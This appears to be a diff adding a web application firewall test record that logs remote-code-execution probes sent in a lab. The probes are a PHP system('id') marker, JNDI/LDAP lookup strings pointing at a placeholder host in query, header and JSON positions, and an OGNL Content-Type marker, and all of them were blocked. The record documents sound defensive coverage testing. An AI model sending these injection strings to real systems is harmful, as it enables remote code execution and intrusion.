@@ -1,0 +1,16 @@
+# WAF-014 — Remote Code Execution commands and expression markers
+- Date/time: 2026-11-27 13:14 (+0545)
+- WAF profile mode used: MITIGATION (paranoia LOW)
+- Request(s) sent (inert markers only):
+  - `?q=<?php system('id'); ?>` → 403 block
+  - `?q=${jndi:ldap://lab.invalid/a}` → 403 block
+  - `User-Agent: ${jndi:ldap://lab.invalid/a}` → 403 block
+  - `X-Api-Version: ${jndi:ldap://lab.invalid/a}` → 403 block
+  - `Content-Type: %{(#a=1)}` (OGNL/Struts2) with POST body → 403 block
+  - JSON body `{"q":"${jndi:ldap://lab.invalid/a}"}` → 403 block
+- WAF response: 403 "Request Blocked" page for every location (query, UA, custom header, Content-Type, JSON body)
+- Incident: DROP events at 13:14:33 (e.g. `63e86d5dc75542d4900a6e0afa666ab4`): Attack Type RCE DROPS, Rule 005031004 (JNDI), Match Zone ARGS, Request Status 403, source 10.254.252.30
+- Origin reached? No — all markers dropped
+- Expected vs actual: Expected: markers mitigated under RCE/framework rules; record coverage locations. Actual: identical; all tested locations covered
+- Status: P
+- Notes: Covers PHP markers, JNDI (query/header/body), and OGNL Content-Type. (Command-injection metacharacter gaps observed separately in WAF-013.)
